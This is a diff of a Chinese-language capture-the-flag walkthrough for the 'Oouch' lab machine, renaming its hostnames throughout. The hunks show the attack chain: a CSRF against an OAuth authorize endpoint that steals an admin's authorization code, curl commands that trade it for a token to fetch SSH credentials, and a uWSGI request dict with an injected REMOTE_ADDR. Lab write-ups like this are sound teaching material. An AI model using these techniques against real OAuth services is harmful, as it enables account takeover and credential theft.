@@ -16,10 +16,10 @@ Oouch 的公开入口由匿名 FTP、SSH 和两个 Web 应用组成。FTP 的项
 先把两个主机名解析到靶机 IP。Linux 攻击机可执行：
 
 ~~~bash
-$ printf '%s consumer.oouch.htb authorization.oouch.htb\n' '<靶机IP>' | sudo tee -a /etc/hosts
+$ printf '%s consumer.oouch.trytopwn.test authorization.oouch.trytopwn.test\n' '<靶机IP>' | sudo tee -a /etc/hosts
 ~~~
 
-随后访问 `http://consumer.oouch.htb:5000/` 和 `http://authorization.oouch.htb:8000/`。不要只用 IP 访问：OAuth 的回调地址包含主机名和端口，主机名不匹配会导致回调与已注册的 redirect URI 不一致。
+随后访问 `http://consumer.oouch.trytopwn.test:5000/` 和 `http://authorization.oouch.trytopwn.test:8000/`。不要只用 IP 访问：OAuth 的回调地址包含主机名和端口，主机名不匹配会导致回调与已注册的 redirect URI 不一致。
 
 匿名 FTP 只提供架构线索，不直接给出凭据。用 curl 读取项目说明：
 
@@ -61,7 +61,7 @@ Django -> Authorization Server
 在 Consumer 的个人资料页启动外部账户连接。浏览器会跳转到 Authorization 的授权页面；完成授权后，Consumer 会收到类似下面的回调：
 
 ~~~text
-http://consumer.oouch.htb:5000/oauth/connect/token?code=<一次性授权码>&state=<随机状态>
+http://consumer.oouch.trytopwn.test:5000/oauth/connect/token?code=<一次性授权码>&state=<随机状态>
 ~~~
 
 不要让自己的浏览器先完成这个回调。授权码应当保持未使用，因为它稍后要由管理员访问器在 qtc 的 Consumer 会话中提交。
@@ -100,7 +100,7 @@ OAuth `state` 的作用不是装饰性参数。客户端在发起授权时生成
 管理员 Documents 中包含开发者应用注册凭据、OAuth 说明，以及 Authorization 资源接口的线索。使用开发者凭据访问：
 
 ~~~text
-http://authorization.oouch.htb:8000/oauth/applications/register/
+http://authorization.oouch.trytopwn.test:8000/oauth/applications/register/
 ~~~
 
 该注册页面通过 HTTP Basic Authentication 识别开发者账户。创建一个 Confidential OAuth Client，授权类型选择 Authorization Code，并将 Redirect URI 设置为自己控制的回调地址。注册过程本身使用正常的表单与 Django CSRF Token。
@@ -110,7 +110,7 @@ http://authorization.oouch.htb:8000/oauth/applications/register/
 准备好客户端后，构造 Authorization 请求，并将最终授权动作放在 GET 查询参数中：
 
 ~~~text
-http://authorization.oouch.htb:8000/oauth/authorize/?client_id=<客户端ID>&response_type=code&redirect_uri=<你的回调地址>&scope=read&state=<随机值>&allow=Authorize
+http://authorization.oouch.trytopwn.test:8000/oauth/authorize/?client_id=<客户端ID>&response_type=code&redirect_uri=<你的回调地址>&scope=read&state=<随机值>&allow=Authorize
 ~~~
 
 把该 URL 作为消息提交给 Consumer 的 Contact 表单。管理员访问器使用已登录为 qtc 的 Authorization 会话访问该 URL。自定义授权视图在 GET 请求中看到 `allow=Authorize` 后，直接创建授权响应，没有要求用户通过带 CSRF Token 的 POST 表单确认。授权码因此被发送到攻击者注册的 Redirect URI。
@@ -122,21 +122,21 @@ $ curl --user '<客户端ID>:<客户端密钥>' \
   --data 'grant_type=authorization_code' \
   --data 'code=<授权码>' \
   --data 'redirect_uri=<注册时的回调地址>' \
-  http://authorization.oouch.htb:8000/oauth/token/
+  http://authorization.oouch.trytopwn.test:8000/oauth/token/
 ~~~
 
 将响应中的 `access_token` 用于资源请求：
 
 ~~~bash
 $ curl --header 'Authorization: Bearer <access_token>' \
-  http://authorization.oouch.htb:8000/api/get_ssh/
+  http://authorization.oouch.trytopwn.test:8000/api/get_ssh/
 ~~~
 
 也可以把请求写成原始 HTTP：
 
 ~~~http
 GET /api/get_ssh/ HTTP/1.1
-Host: authorization.oouch.htb:8000
+Host: authorization.oouch.trytopwn.test:8000
 Authorization: Bearer <access_token>
 ~~~
 
@@ -285,11 +285,11 @@ values = {
     "REQUEST_METHOD": "POST",
     "REQUEST_URI": "/contact",
     "DOCUMENT_BODY": body.decode("ascii"),
-    "HTTP_HOST": "consumer.oouch.htb:5000",
+    "HTTP_HOST": "consumer.oouch.trytopwn.test:5000",
     "CONTENT_LENGTH": str(len(body)),
     "CONTENT_TYPE": "application/x-www-form-urlencoded",
     "HTTP_COOKIE": "session=" + cookie,
-    "SERVER_NAME": "consumer.oouch.htb",
+    "SERVER_NAME": "consumer.oouch.trytopwn.test",
     "SERVER_PORT": "5000",
     "REMOTE_ADDR": injected_address,
 }
